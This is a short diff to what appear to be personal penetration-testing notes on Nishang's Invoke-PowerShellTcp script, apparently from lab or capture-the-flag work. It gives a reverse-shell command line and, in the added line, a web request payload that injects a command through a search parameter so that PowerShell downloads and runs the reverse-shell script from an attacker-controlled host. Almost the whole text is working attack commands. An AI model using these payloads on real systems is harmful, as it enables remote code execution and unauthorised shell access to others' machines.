@@ -9,3 +9,4 @@ Invoke-PowerShellTcp
 * cd nishang/Shells
 * https://github.com/samratashok/nishang/blob/master/Shells/Invoke-PowerShellTcp.ps1
 * Reverse shell: PS > Invoke-PowerShellTcp -Reverse -IPAddress 192.168.254.226 -Port 4444
+* `GET /?search=%00{.exec|C:\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe IEX(New-Object Net.Webclient).downloadString('http://10.10.14.15/Invoke-PowerShellTcp.ps1').}`
